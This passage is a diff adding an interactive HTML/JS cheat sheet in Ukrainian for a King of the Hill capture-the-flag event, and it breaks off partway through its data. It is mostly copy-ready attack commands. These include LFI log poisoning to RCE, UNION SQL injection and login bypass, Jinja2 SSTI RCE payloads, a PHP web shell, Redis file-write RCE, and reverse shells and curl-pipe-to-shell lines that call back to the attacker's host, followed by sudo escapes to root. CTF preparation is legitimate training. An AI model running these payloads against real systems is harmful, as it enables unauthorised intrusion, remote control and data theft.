@@ -1,0 +1,745 @@
+<title>KotH Attack Map</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<style>
+  /* Layout: node-graph flow (entry → branches → foothold → root → hold) on the left,
+     sticky command panel on the right; collapses to one column with an inline panel on phones. */
+  :root{
+    --bg:#f4f5f7; --surface:#ffffff; --surface-2:#eef0f3; --line:#d6dae1;
+    --fg:#1a1f27; --muted:#5d6675; --faint:#8a93a3;
+    --crown:#b67c0b;         /* king / recon accent */
+    --crown-soft:#f3e4c2;
+    --link:#1f7a86;          /* interactive / service */
+    --link-soft:#d2ebee;
+    --danger:#c0392b;        /* ban / destructive */
+    --danger-soft:#f6ddd8;
+    --ok:#2f8f5b;            /* allowed / legal */
+    --ok-soft:#d6ecdf;
+    --violet:#6d4bb0;        /* foothold */
+    --violet-soft:#e4dcf4;
+    --code-bg:#1b2430; --code-fg:#e6edf3; --code-key:#f0c674; --code-cm:#7f93a8;
+    --radius:14px;
+    --mono:'JetBrains Mono',ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+    --head:'Chakra Petch',system-ui,sans-serif;
+    --body:'Inter',system-ui,sans-serif;
+  }
+  @media (prefers-color-scheme:dark){:root:not([data-theme="light"]){
+    --bg:#0d1117; --surface:#151b24; --surface-2:#1b222d; --line:#2a333f;
+    --fg:#e7edf4; --muted:#9aa6b6; --faint:#6b7786;
+    --crown:#e8b14c; --crown-soft:#3a2f17;
+    --link:#53c6d4; --link-soft:#123038;
+    --danger:#e5665b; --danger-soft:#3a1c19;
+    --ok:#5cc08a; --ok-soft:#163026;
+    --violet:#b093f0; --violet-soft:#241c3a;
+    --code-bg:#0a0f16; --code-fg:#e6edf3; --code-key:#f0c674; --code-cm:#6b7d91;
+    color-scheme:dark;
+  }}
+  :root[data-theme="dark"]{
+    --bg:#0d1117; --surface:#151b24; --surface-2:#1b222d; --line:#2a333f;
+    --fg:#e7edf4; --muted:#9aa6b6; --faint:#6b7786;
+    --crown:#e8b14c; --crown-soft:#3a2f17;
+    --link:#53c6d4; --link-soft:#123038;
+    --danger:#e5665b; --danger-soft:#3a1c19;
+    --ok:#5cc08a; --ok-soft:#163026;
+    --violet:#b093f0; --violet-soft:#241c3a;
+    --code-bg:#0a0f16; --code-fg:#e6edf3; --code-key:#f0c674; --code-cm:#6b7d91;
+    color-scheme:dark;
+  }
+
+  *{box-sizing:border-box}
+  body{background:var(--bg);color:var(--fg);font-family:var(--body);line-height:1.5;
+    -webkit-font-smoothing:antialiased}
+  .wrap{padding-left:max(16px,env(safe-area-inset-left,0px));
+    padding-right:max(16px,env(safe-area-inset-right,0px));
+    padding-block:18px;max-width:1240px;margin:0 auto}
+
+  /* header */
+  header.top{display:flex;align-items:flex-start;justify-content:space-between;gap:14px;flex-wrap:wrap}
+  .brand h1{font-family:var(--head);font-weight:600;letter-spacing:.3px;margin:0;
+    font-size:clamp(1.4rem,4vw,2rem);text-wrap:balance}
+  .brand .crumbs{color:var(--muted);font-size:.86rem;margin-top:3px}
+  .brand .crumbs b{color:var(--crown)}
+  .theme-btn{font-family:var(--mono);font-size:.74rem;color:var(--muted);background:var(--surface);
+    border:1px solid var(--line);border-radius:999px;padding:6px 12px;cursor:pointer}
+  .theme-btn:hover{color:var(--fg)}
+
+  .ban{margin-top:14px;display:flex;flex-wrap:wrap;gap:8px}
+  .chip{font-family:var(--mono);font-size:.72rem;padding:5px 10px;border-radius:999px;
+    border:1px solid var(--line);color:var(--muted);background:var(--surface);white-space:nowrap}
+  .chip.bad{color:var(--danger);border-color:color-mix(in srgb,var(--danger) 40%,transparent);background:var(--danger-soft)}
+  .chip.good{color:var(--ok);border-color:color-mix(in srgb,var(--ok) 40%,transparent);background:var(--ok-soft)}
+
+  /* two-column shell */
+  .shell{margin-top:18px;display:grid;grid-template-columns:minmax(0,1fr);gap:18px}
+  @media(min-width:960px){.shell{grid-template-columns:minmax(0,1fr) 420px;align-items:start}}
+
+  /* graph */
+  .graph{position:relative;background:
+      radial-gradient(circle at 1px 1px, var(--line) 1px, transparent 0) 0 0/22px 22px;
+    border:1px solid var(--line);border-radius:var(--radius);padding:16px 14px 20px;overflow:hidden}
+  svg.wires{position:absolute;inset:0;width:100%;height:100%;pointer-events:none;z-index:0}
+  .tiers{position:relative;z-index:1;display:flex;flex-direction:column;gap:30px}
+  .tier{display:flex;flex-wrap:wrap;gap:12px;justify-content:center}
+  .tier.branches{gap:10px}
+  .tier-label{width:100%;text-align:center;font-family:var(--mono);font-size:.68rem;
+    letter-spacing:1.5px;text-transform:uppercase;color:var(--faint);margin-bottom:-14px}
+
+  .node{position:relative;min-width:0;text-align:left;cursor:pointer;background:var(--surface);
+    border:1px solid var(--line);border-left:4px solid var(--nc,var(--line));border-radius:11px;
+    padding:9px 12px;display:flex;flex-direction:column;gap:2px;transition:transform .12s,box-shadow .12s;
+    font-family:inherit;color:inherit}
+  .node:hover{transform:translateY(-2px);box-shadow:0 6px 18px -10px rgba(0,0,0,.4)}
+  .node:focus-visible{outline:2px solid var(--link);outline-offset:2px}
+  .node .nt{font-family:var(--head);font-weight:600;font-size:.95rem;line-height:1.15}
+  .node .ns{font-size:.73rem;color:var(--muted);font-family:var(--mono)}
+  .node.active{background:var(--nc-soft,var(--surface-2));box-shadow:0 0 0 2px var(--nc,var(--link)) inset}
+  .node.wide{min-width:190px}
+  .tier.entry .node,.tier.cap .node{min-width:230px}
+
+  .node .tag{position:absolute;top:8px;right:9px;font-family:var(--mono);font-size:.6rem;
+    color:var(--faint)}
+
+  /* color classes */
+  .c-recon{--nc:var(--crown);--nc-soft:var(--crown-soft)}
+  .c-svc{--nc:var(--link);--nc-soft:var(--link-soft)}
+  .c-foot{--nc:var(--violet);--nc-soft:var(--violet-soft)}
+  .c-root{--nc:var(--danger);--nc-soft:var(--danger-soft)}
+  .c-hold{--nc:var(--ok);--nc-soft:var(--ok-soft)}
+
+  /* panel */
+  .panel{background:var(--surface);border:1px solid var(--line);border-radius:var(--radius);
+    overflow:hidden}
+  @media(min-width:960px){.panel{position:sticky;top:env(safe-area-inset-top,10px);
+    max-height:calc(100vh - 40px);display:flex;flex-direction:column}}
+  .panel-head{padding:16px 16px 13px;border-bottom:1px solid var(--line);
+    border-top:4px solid var(--nc,var(--link));background:var(--nc-soft,var(--surface-2))}
+  .panel-head .kick{font-family:var(--mono);font-size:.66rem;letter-spacing:1.5px;text-transform:uppercase;
+    color:var(--nc,var(--muted));font-weight:700}
+  .panel-head h2{font-family:var(--head);font-weight:600;margin:3px 0 4px;font-size:1.3rem;line-height:1.1}
+  .panel-head p{margin:0;color:var(--muted);font-size:.84rem}
+  .panel-body{padding:14px 16px 18px;overflow-y:auto}
+
+  .grp{margin-top:16px}
+  .grp:first-child{margin-top:4px}
+  .grp h3{font-family:var(--head);font-weight:600;font-size:.9rem;margin:0 0 8px;
+    display:flex;align-items:center;gap:7px}
+  .grp h3 .dot{width:7px;height:7px;border-radius:50%;background:var(--nc,var(--link));flex:none}
+  .grp.warn h3{color:var(--danger)}
+  .grp.warn h3 .dot{background:var(--danger)}
+
+  .cmd{position:relative;background:var(--code-bg);border-radius:9px;margin-bottom:7px;
+    border:1px solid transparent}
+  .cmd.bad{border-color:color-mix(in srgb,var(--danger) 45%,transparent)}
+  .cmd pre{margin:0;padding:9px 40px 9px 11px;overflow-x:auto;font-family:var(--mono);
+    font-size:.775rem;line-height:1.5;color:var(--code-fg);white-space:pre}
+  .cmd .note{display:block;padding:0 11px 8px;font-family:var(--mono);font-size:.68rem;color:var(--code-cm)}
+  .cmd .cp{position:absolute;top:6px;right:6px;width:26px;height:26px;border-radius:6px;
+    border:1px solid #ffffff22;background:#ffffff10;color:#cfd8e3;cursor:pointer;font-size:.66rem;
+    display:flex;align-items:center;justify-content:center;font-family:var(--mono)}
+  .cmd .cp:hover{background:#ffffff1f;color:#fff}
+  .cmd .cp.done{color:var(--ok);border-color:var(--ok)}
+
+  .nexts{margin-top:18px;border-top:1px dashed var(--line);padding-top:13px}
+  .nexts .lbl{font-family:var(--mono);font-size:.68rem;letter-spacing:1px;text-transform:uppercase;
+    color:var(--faint);margin-bottom:8px}
+  .nexts .row{display:flex;flex-wrap:wrap;gap:7px}
+  .goto{font-family:var(--mono);font-size:.74rem;padding:6px 11px;border-radius:999px;cursor:pointer;
+    background:var(--surface-2);border:1px solid var(--line);color:var(--fg);display:inline-flex;
+    align-items:center;gap:6px}
+  .goto:hover{border-color:var(--link);color:var(--link)}
+  .goto::before{content:"→";color:var(--faint)}
+
+  .foot{margin-top:22px;color:var(--faint);font-size:.76rem;font-family:var(--mono);text-align:center;
+    line-height:1.6}
+  .foot b{color:var(--danger)}
+  @media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap">
+
+<div class="wrap">
+  <header class="top">
+    <div class="brand">
+      <h1>KotH Attack Map</h1>
+      <div class="crumbs">BEST CTF '26 · King of the Hill · ціль <b>10.0.N0.10</b> · ти <b>10.8.N.x</b> · вершина = <b>/root/king.txt</b></div>
+    </div>
+    <button class="theme-btn" id="theme" type="button">◐ тема</button>
+  </header>
+
+  <div class="ban">
+    <span class="chip good">root → king.txt</span>
+    <span class="chip good">розумний патч</span>
+    <span class="chip good">pkill -t pts/N разово</span>
+    <span class="chip bad">знести сервіс / машину</span>
+    <span class="chip bad">чіпати прапорці</span>
+    <span class="chip bad">фаєрвол-блок · флуд · DoS</span>
+    <span class="chip bad">атака сусідів з гори</span>
+    <span class="chip bad">AI під час гри · −30%</span>
+  </div>
+
+  <div class="shell">
+    <section class="graph" aria-label="Граф атаки">
+      <svg class="wires" id="wires" preserveAspectRatio="none" aria-hidden="true"></svg>
+      <div class="tiers" id="tiers"></div>
+    </section>
+
+    <aside class="panel" id="panel">
+      <div class="panel-head" id="phead">
+        <div class="kick" id="pkick"></div>
+        <h2 id="ptitle"></h2>
+        <p id="pdesc"></p>
+      </div>
+      <div class="panel-body" id="pbody"></div>
+    </aside>
+  </div>
+
+  <div class="foot">
+    Довідник для підготовки. 14 листопада під час етапів AI заборонений (правило 3.6) — <b>під час гри працюй сама/командою</b>.
+  </div>
+</div>
+
+<script>
+// ---------- data ----------
+const C={recon:'c-recon',svc:'c-svc',foot:'c-foot',root:'c-root',hold:'c-hold'};
+const N={
+ entry:{tier:0,cat:'recon',kick:'Вершина 0',title:'VPN + Скан',tag:'start',
+  sub:'підключись і визнач порти',
+  desc:'Підніми тунель, переконайся що ціль жива, проскануй усі порти. Головне правило: тип сервісу визначай банером, а не номером порту.',
+  groups:[
+   {h:'VPN',items:[
+    {c:'sudo apt install -y wireguard resolvconf',n:'встановити (один раз)'},
+    {c:'cp /mnt/c/Users/<user>/Downloads/bestctf26.conf ~/ctf/',n:'перенести конфіг з Windows'},
+    {c:'cd ~/ctf && sudo wg-quick up ./bestctf26.conf',n:'підняти тунель'},
+    {c:'sudo wg show',n:'має бути "latest handshake"'},
+    {c:'ip a',n:'твоя адреса 10.8.N.x — запам’ятай N'},
+    {c:'curl -s http://10.0.N0.10/ | head -3',n:'ціль відповідає?'},
+    {c:'sudo wg-quick down ./bestctf26.conf',n:'опустити тунель'},
+   ]},
+   {h:'Якщо не піднімається',items:[
+    {c:'sudo apt install -y resolvconf',n:'"resolvconf: command not found"'},
+    {c:'wsl --update ; wsl --shutdown',n:'PowerShell: модуль ядра у WSL, тоді зайди знову'},
+    {c:'MTU = 1380  →  MTU = 1280',n:'у конфігу, якщо SSH/файли зависають'},
+    {c:'Ctrl+C',n:'якщо застрягла в режимі  >  (незакриті лапки)'},
+   ]},
+   {h:'Скан портів',items:[
+    {c:'nmap -p- --min-rate 10000 -T4 -Pn 10.0.N0.10 -oN fast.txt',n:'усі 65535 портів'},
+    {c:'nmap -sC -sV -p <знайдені> -Pn 10.0.N0.10 -oN deep.txt',n:'версії + дефолтні скрипти'},
+    {c:'rustscan -a 10.0.N0.10 --range 1-65535 -- -sC -sV',n:'дуже швидко, тоді віддає в nmap'},
+    {c:'sudo nmap -sU --top-ports 100 -Pn 10.0.N0.10',n:'UDP топ-100'},
+    {c:'for p in $(seq 1 65535); do (echo >/dev/tcp/10.0.N0.10/$p) 2>/dev/null && echo open $p; done',n:'без інструментів (bash)'},
+   ]},
+   {h:'⚑ Визнач СЕРВІС банером, не портом',items:[
+    {c:'nmap -sV -p- 10.0.N0.10',n:'-sV читає банер, а не вгадує по номеру'},
+    {c:'nc -nv 10.0.N0.10 <порт>',n:'подивись, що відповість'},
+    {c:'printf \'HEAD / HTTP/1.0\\r\\n\\r\\n\' | nc 10.0.N0.10 <порт>',n:'сирий банер'},
+    {c:'SSH-2.0-OpenSSH → SSH (навіть на 80) · Werkzeug → Flask · 220..FTP → FTP',n:'як читати банер'},
+   ]},
+  ],
+  next:['ftp','http','flask','ssh','smb','db','weird']},
+
+ ftp:{tier:1,cat:'svc',kick:'Гілка A',title:'FTP',tag:':21',sub:'anonymous?',
+  desc:'Спробуй анонімний вхід — часто там одразу лежать файли з кредами або флагами.',
+  groups:[{h:'Вхід',items:[
+    {c:'ftp 10.0.N0.10',n:'anonymous / anonymous (або Enter)'},
+    {c:'ls -la ; get <file> ; binary ; mget *',n:'у сесії'},
+    {c:'curl ftp://10.0.N0.10/ --user anonymous:anonymous',n:'неінтерактивно'},
+    {c:'wget -r ftp://anonymous:anonymous@10.0.N0.10/',n:'вивантажити все'},
+    {c:'nmap --script ftp-anon,ftp-syst -p 21 10.0.N0.10',n:'перевірка nmap'},
+  ]},{h:'З кредами',items:[
+    {c:'curl ftp://10.0.N0.10/secret.txt --user bob:Passw0rd',n:'якщо знайшла логін/пароль'},
+  ]}],
+  next:['ssh','foothold']},
+
+ http:{tier:1,cat:'svc',kick:'Гілка B',title:'HTTP / HTTPS',tag:':80·443',sub:'enum · LFI · RCE',
+  desc:'Найбагатша гілка. Огляд → перебір директорій → LFI/SQLi/upload → RCE. Флаги часто в robots, коментарях, бекапах, config.',
+  groups:[
+   {h:'Огляд',items:[
+    {c:'curl -I http://10.0.N0.10/',n:'сервер, редіректи'},
+    {c:'curl -s http://10.0.N0.10/ | head -80',n:'HTML — дивись коментарі'},
+    {c:'curl -s http://10.0.N0.10/ | grep -o \'<!--.*-->\'',n:'флаги в HTML-коментарях'},
+    {c:'curl -s http://10.0.N0.10/robots.txt',n:'сховані шляхи'},
+    {c:'curl -sk https://10.0.N0.10/',n:'https (-k = ігнор серта)'},
+    {c:'whatweb http://10.0.N0.10/ ; nikto -h http://10.0.N0.10/',n:'технології / відомі діри'},
+   ]},
+   {h:'Перебір контенту',items:[
+    {c:'gobuster dir -u http://10.0.N0.10 -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,bak,zip',n:'директорії + файли'},
+    {c:'for w in admin api flag source backup dev config login upload internal secret .git .env; do echo "$(curl -s -o /dev/null -w \'%{http_code}\' http://10.0.N0.10/$w)  /$w"; done',n:'без інструментів — шукай 200/301/403'},
+    {c:'curl -s http://10.0.N0.10/backup/',n:'зі слешем! (без = 301)'},
+   ]},
+   {h:'Завжди руками',items:[
+    {c:'curl -s http://10.0.N0.10/.git/HEAD',n:'є → git-dumper, увесь код'},
+    {c:'curl -s http://10.0.N0.10/.env',n:'креди'},
+    {c:'curl -s http://10.0.N0.10/backup/backup.zip -o b.zip && unzip -o b.zip',n:'+ дивись zip-коментар!'},
+    {c:'curl -s http://10.0.N0.10/config.php.bak',n:'.bak віддає код як текст'},
+   ]},
+   {h:'LFI — ?page= ?file= ?include=',items:[
+    {c:'curl -s "http://10.0.N0.10/?page=/etc/passwd"',n:'системні файли'},
+    {c:'curl -s "http://10.0.N0.10/?page=../../../../etc/passwd"',n:'з обходом шляху'},
+    {c:'curl -s "http://10.0.N0.10/?page=....//....//etc/passwd"',n:'обхід фільтра ../'},
+    {c:'curl -s "http://10.0.N0.10/?page=php://filter/convert.base64-encode/resource=config.php" | base64 -d',n:'вихідний код php'},
+    {c:'getsrc(){ curl -s "http://10.0.N0.10/?page=php://filter/convert.base64-encode/resource=$1" | base64 -d; }',n:'функція: getsrc config.php'},
+   ]},
+   {h:'LFI → RCE',items:[
+    {c:'curl -s -A "<?php system(\\$_GET[\'c\']); ?>" http://10.0.N0.10/',n:'1) отруїти лог через User-Agent'},
+    {c:'curl -s "http://10.0.N0.10/?page=/var/log/nginx/access.log&c=id"',n:'2) підключити лог → виконати'},
+    {c:'curl -s "http://10.0.N0.10/?page=php://input" --data \'<?php system("id"); ?>\'',n:'через php://input (POST)'},
+    {c:'curl -s "http://10.0.N0.10/?page=data://text/plain;base64,$(echo \'<?php system("id");?>\'|base64)"',n:'через data://'},
+   ]},
+   {h:'SQLi — крок за кроком до таблиці',items:[
+    {c:'місце інжекту: URL  ?id=1   або поле форми',n:'payload дописуєш після значення; "-- -" коментує решту запиту; пробіл у URL = %20'},
+    {c:"'",n:'1) вразливо? додай одну лапку → помилка SQL = так'},
+    {c:"' ORDER BY 1-- -",n:'2) к-сть стовпців: пробуй 1,2,3... поки не зламається (останнє робоче = к-сть)'},
+    {c:"' UNION SELECT 1,2,3-- -",n:'3) які стовпці видно на сторінці (стільки чисел, скільки в кроці 2)'},
+    {c:"' UNION SELECT 1,version(),database()-- -",n:'4) версія і назва БД — у видимі стовпці з кроку 3'},
+    {c:"' UNION SELECT 1,table_name,3 FROM information_schema.tables WHERE table_schema=database()-- -",n:'5) ПЕРЕЛІК ТАБЛИЦЬ бази'},
+    {c:"' UNION SELECT 1,column_name,3 FROM information_schema.columns WHERE table_name=0x7573657273-- -",n:'6) стовпці таблиці users (0x7573657273 = hex для "users", обходить лапки)'},
+    {c:"' UNION SELECT 1,username,password FROM users-- -",n:'7) ДІСТАТИ ДАНІ з таблиці'},
+    {c:"admin'-- -        ' OR 1=1-- -",n:'обхід логіну: коментує перевірку пароля'},
+    {c:'sqlmap -u "http://10.0.N0.10/item?id=1" --batch --dump',n:'якщо руками важко — автомат (--dbs --tables --dump)'},
+   ]},
+   {h:'Інші дірки',items:[
+    {c:'; id   | id   $(id)   `id`   %0aid',n:'command injection у полях вводу'},
+    {c:'?url=http://127.0.0.1:6379/',n:'SSRF → внутрішні сервіси (Redis, 127.0.0.1)'},
+    {c:'<!DOCTYPE x [<!ENTITY e SYSTEM "file:///etc/passwd">]><x>&e;</x>',n:'XXE де приймає XML'},
+    {c:'echo \'<?php system($_GET["c"]); ?>\' > sh.phtml',n:'upload web shell (обхід фільтра .php)'},
+   ]},
+  ],
+  next:['foothold','ssh']},
+
+ flask:{tier:1,cat:'svc',kick:'Гілка C',title:'Flask / Python',tag:'Werkzeug',sub:'SSTI · debug',
+  desc:'Сервер Werkzeug/Python = Flask. Головний вектор — SSTI (Jinja2) і debug-консоль Werkzeug, обидва дають RCE.',
+  groups:[
+   {h:'Розвідка',items:[
+    {c:'curl -sI http://10.0.N0.10:5000/',n:'Server: Werkzeug/x Python/x'},
+    {c:'gobuster dir -u http://10.0.N0.10:5000/ -w /usr/share/wordlists/dirb/common.txt',n:'маршрути нестандартні'},
+    {c:'for w in api flag admin debug console login user status source app; do echo "$(curl -s -o /dev/null -w \'%{http_code}\' http://10.0.N0.10:5000/$w) /$w"; done',n:'перебір руками'},
+   ]},
+   {h:'SSTI (Jinja2)',items:[
+    {c:'curl -s "http://10.0.N0.10:5000/?name={{7*7}}"',n:'49 → вразливо'},
+    {c:"curl -s \"http://10.0.N0.10:5000/?name={{cycler.__init__.__globals__.os.popen('id').read()}}\"",n:'SSTI → RCE'},
+    {c:"curl -s \"http://10.0.N0.10:5000/?name={{config.__class__.__init__.__globals__['os'].popen('id').read()}}\"",n:'альтернативний payload'},
+   ]},
+   {h:'Debug / API',items:[
+    {c:'curl -s "http://10.0.N0.10:5000/неіснуючий"',n:'шукай "Werkzeug Debugger" / Traceback → консоль = RCE'},
+    {c:'curl -s http://10.0.N0.10:5000/api/ | python3 -m json.tool',n:'API як JSON'},
+    {c:'curl -s -X POST http://10.0.N0.10:5000/api/login -d \'{"u":"admin","p":"admin"}\' -H \'Content-Type: application/json\'',n:'дефолтні креди'},
+    {c:'JWT → jwt.io → alg:none / слабкий секрет',n:'якщо є токен'},
+   ]},
+  ],
+  next:['foothold']},
+
+ ssh:{tier:1,cat:'svc',kick:'Гілка D',title:'SSH',tag:':22·?',sub:'потрібні креди',
+  desc:'SSH може бути на будь-якому порту (шукай банером). Креди беруться з config.php, /etc/passwd, реюзу пароля БД. Вхід = ти всередині → одразу privesc.',
+  groups:[
+   {h:'Вхід',items:[
+    {c:'ssh user@10.0.N0.10',n:'пароль'},
+    {c:'ssh -p 80 user@10.0.N0.10',n:'SSH на НЕ-22 порту'},
+    {c:'ssh -i id_rsa user@10.0.N0.10',n:'по ключу'},
+    {c:'chmod 600 id_rsa',n:'інакше SSH відмовить'},
+    {c:'ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null user@10.0.N0.10',n:'без питання про fingerprint'},
+   ]},
+   {h:'Звідки креди',items:[
+    {c:'curl -s "http://10.0.N0.10/?page=/etc/passwd" | grep -E \'bash|sh$\'',n:'імена юзерів'},
+    {c:'curl -s "http://10.0.N0.10/?page=/home/bob/.ssh/id_rsa" > id_rsa; chmod 600 id_rsa',n:'ключ через LFI'},
+    {c:'пароль з config.php / .env / БД → той самий на SSH',n:'реюз — працює дуже часто'},
+   ]},
+  ],
+  next:['privesc','foothold']},
+
+ smb:{tier:1,cat:'svc',kick:'Гілка E',title:'SMB / NFS',tag:':445·2049',sub:'шари · експорти',
+  desc:'Відкриті шари й NFS-експорти часто містять креди або флаги без жодного пароля.',
+  groups:[{h:'SMB',items:[
+    {c:'smbclient -L //10.0.N0.10/ -N',n:'список шар без пароля'},
+    {c:'smbclient //10.0.N0.10/share -N',n:'зайти: ls, get, recurse ON'},
+    {c:'smbmap -H 10.0.N0.10',n:'права на шарах'},
+    {c:'enum4linux -a 10.0.N0.10',n:'юзери, шари, політики'},
+    {c:'nmap --script smb-vuln* -p445 10.0.N0.10',n:'відомі діри'},
+  ]},{h:'NFS',items:[
+    {c:'showmount -e 10.0.N0.10',n:'що експортується'},
+    {c:'sudo mount -t nfs 10.0.N0.10:/export /mnt/nfs',n:'примонтувати'},
+  ]}],
+  next:['ssh','foothold']},
+
+ db:{tier:1,cat:'svc',kick:'Гілка F',title:'Бази даних',tag:'3306·6379',sub:'креди · RCE',
+  desc:'MySQL/Postgres/Redis/Mongo. Часто root без пароля. Таблиці users/creds → реюз на SSH. Redis/MySQL FILE → запис файлу → RCE.',
+  groups:[{h:'Підключення',items:[
+    {c:'mysql -h 10.0.N0.10 -u root',n:'часто root без пароля'},
+    {c:'SHOW DATABASES; USE app; SHOW TABLES; SELECT * FROM users;',n:'у MySQL'},
+    {c:'psql -h 10.0.N0.10 -U postgres',n:'Postgres'},
+    {c:'redis-cli -h 10.0.N0.10',n:'тоді: INFO ; KEYS * ; GET flag'},
+    {c:'mongo 10.0.N0.10',n:'show dbs; use x; db.c.find()'},
+  ]},{h:'Redis → RCE',items:[
+    {c:'CONFIG SET dir /var/www/html ; CONFIG SET dbfilename sh.php ; SAVE',n:'записати web shell / SSH-ключ'},
+  ]}],
+  next:['ssh','foothold']},
+
+ weird:{tier:1,cat:'svc',kick:'Гілка G',title:'Дивні порти',tag:':31337',sub:'банер → гілка',
+  desc:'Нестандартний порт? Визнач банером тип сервісу і йди відповідною гілкою. Саморобний TCP-сервіс ламай логікою вводу.',
+  groups:[{h:'Ідентифікація',items:[
+    {c:'nc -nv 10.0.N0.10 31337',n:'банер; спробуй help, version, Enter'},
+    {c:'curl -sI http://10.0.N0.10:31337/',n:'це веб? Werkzeug → гілка Flask'},
+    {c:'printf \'GET / HTTP/1.0\\r\\n\\r\\n\' | nc 10.0.N0.10 31337',n:'сирий HTTP-запит'},
+    {c:'nmap -sV -p 31337 10.0.N0.10',n:'що за сервіс'},
+  ]},{h:'Варіанти "заумного"',items:[
+    {c:'SSH на 80 / веб на 22 → дивись банер, не номер',n:'0.3'},
+    {c:'curl -H \'Host: internal\' http://10.0.N0.10/',n:'веб тільки по Host-заголовку'},
+    {c:'port knocking → послідовність конектів',n:'сервіс за knock-портом'},
+    {c:'curl -k → глянь CN серта',n:'HTTPS самопідписаний → підказка до vhost'},
+  ]}],
+  next:['flask','foothold']},
+
+ foothold:{tier:2,cat:'foot',kick:'Крок',title:'Foothold + Shell',tag:'shell',sub:'reverse shell → TTY',
+  desc:'Отримала RCE → підніми reverse shell у listener (там, де VPN!) і стабілізуй TTY. На цілі немає інтернету — інструменти хостиш у себе.',
+  groups:[
+   {h:'Listener у себе',items:[
+    {c:'rlwrap nc -lvnp 4444',n:'там, де піднятий VPN'},
+   ]},
+   {h:'Reverse shell на цілі',items:[
+    {c:'bash -i >& /dev/tcp/10.8.N.x/4444 0>&1',n:'bash'},
+    {c:'python3 -c \'import socket,os,pty;s=socket.socket();s.connect(("10.8.N.x",4444));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")\'',n:'python'},
+    {c:'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.8.N.x 4444 >/tmp/f',n:'mkfifo (старий nc)'},
+   ]},
+   {h:'Стабілізувати TTY',items:[
+    {c:'python3 -c \'import pty;pty.spawn("/bin/bash")\'',n:'1) тоді Ctrl+Z'},
+    {c:'stty raw -echo; fg',n:'2) у себе'},
+    {c:'export TERM=xterm; stty rows 50 columns 200',n:'3) у shell'},
+   ]},
+   {h:'Передати інструменти',items:[
+    {c:'cd ~/ctf/tools && python3 -m http.server 80',n:'у себе'},
+    {c:'curl http://10.8.N.x/linpeas.sh | sh',n:'на цілі'},
+   ]},
+  ],
+  next:['pivot']},
+
+ pivot:{tier:2.5,cat:'foot',kick:'Крок',title:'Pivot / Тунелі',tag:'127.0.0.1',sub:'дістати локальні сервіси',
+  desc:'Сервіс на цілі слухає лише 127.0.0.1 → ззовні не видно. Тунель "простягає" цей порт до тебе, щоб бити своїми інструментами. Ознака: у ss -tlnp є порт, якого НЕ було в зовнішньому nmap.',
+  groups:[
+   {h:'Нащо це',items:[
+    {c:'ss -tlnp',n:'сервіс на 127.0.0.1, якого нема в зовнішньому nmap = ціль для пайвоту'},
+    {c:'внутрішня БД / адмінка / API',n:'там часто флаг або шлях до root, а ззовні вони недоступні'},
+   ]},
+   {h:'ssh -L (коли є SSH-доступ)',items:[
+    {c:'ssh -L 9000:127.0.0.1:6379 user@10.0.N0.10',n:'локальний 9000 у тебе → 127.0.0.1:6379 на цілі'},
+    {c:'redis-cli -h 127.0.0.1 -p 9000',n:'бʼєш по сервісу цілі, ніби він у тебе локально'},
+   ]},
+   {h:'chisel (лише shell, без SSH)',items:[
+    {c:'./chisel server -p 8000 --reverse',n:'у себе'},
+    {c:'./chisel client 10.8.N.x:8000 R:9000:127.0.0.1:6379',n:'на цілі (chisel тягнеш через http.server)'},
+    {c:'redis-cli -h 127.0.0.1 -p 9000',n:'той самий доступ у тебе'},
+   ]},
+   {h:'socat (грубий релей на цілі)',items:[
+    {c:'socat TCP-LISTEN:9000,fork TCP:127.0.0.1:6379',n:'на цілі: відкриває внутрішній порт назовні'},
+    {c:'redis-cli -h 10.0.N0.10 -p 9000',n:'зі своєї машини напряму'},
+    {c:'⚠ видно ВСІМ командам — на KotH краще ssh -L / chisel',n:'їхні тунелі йдуть лише до тебе'},
+   ]},
+  ],
+  next:['privesc']},
+
+ privesc:{tier:3,cat:'root',kick:'Крок',title:'Privesc → ROOT',tag:'root',sub:'15 блоків — enum підкаже який',
+  desc:'Став root будь-яким вектором. Почни з enum (група 0) — вона підкаже, який шлях відкритий. Кожна група = окремий спосіб. Конкретні трюки для бінарників — gtfobins.github.io (тримай офлайн).',
+  groups:[
+   {h:'⚑ Як це запускати — прочитай',items:[
+    {c:'whoami; id',n:'ПЕРШЕ: ти на цілі? (не cortis@DESKTOP). Усе нижче виконуєш НА ЦІЛІ, у shell з foothold'},
+    {c:'цикл: enum (гр.0) → читаєш вивід → бачиш що погано → береш шаблон → підставляєш РЕАЛЬНІ імена → id',n:'це не одна кнопка, а петля'},
+    {c:'заглушки ./suid_bin  <unit>  ХЕШ  /path/  — заміни тим, що показав enum',n:'напр. ./suid_bin → /usr/bin/cat'},
+    {c:'id   # після КОЖНОЇ спроби',n:'uid=0(root) → вийшло. інакше наступний вектор'},
+   ]},
+   {h:'0 · Старт — enum',items:[
+    {c:'id; sudo -l; uname -a',n:'хто я, що можу, яке ядро'},
+    {c:'curl http://10.8.N.x/linpeas.sh | sh',n:'автоскан усіх векторів одразу'},
+    {c:'./pspy64',n:'cron і процеси root живцем, навіть без root'},
+    {c:'find / -perm -4000 -type f 2>/dev/null',n:'SUID-бінарі'},
+    {c:'find / -perm -2000 -type f 2>/dev/null',n:'SGID-бінарі'},
+    {c:'getcap -r / 2>/dev/null',n:'capabilities'},
+   ]},
+   {h:'1 · sudo (докладно)',items:[
+    {c:'sudo -l',n:'головне: що дозволено як root. читай кожен рядок'},
+    {c:'(root) NOPASSWD: /usr/bin/find',n:'приклад виводу → шукай цей бінар на gtfobins.github.io'},
+    {c:'sudo find . -exec /bin/sh \\; -quit',n:'find → root-shell'},
+    {c:'sudo vim -c \':!/bin/sh\'',n:'vim / vi'},
+    {c:'sudo less /etc/profile   →   !/bin/sh',n:'less / more / man → введи !sh всередині'},
+    {c:'sudo awk \'BEGIN {system("/bin/sh")}\'',n:'awk'},
+    {c:'sudo env /bin/sh',n:'env'},
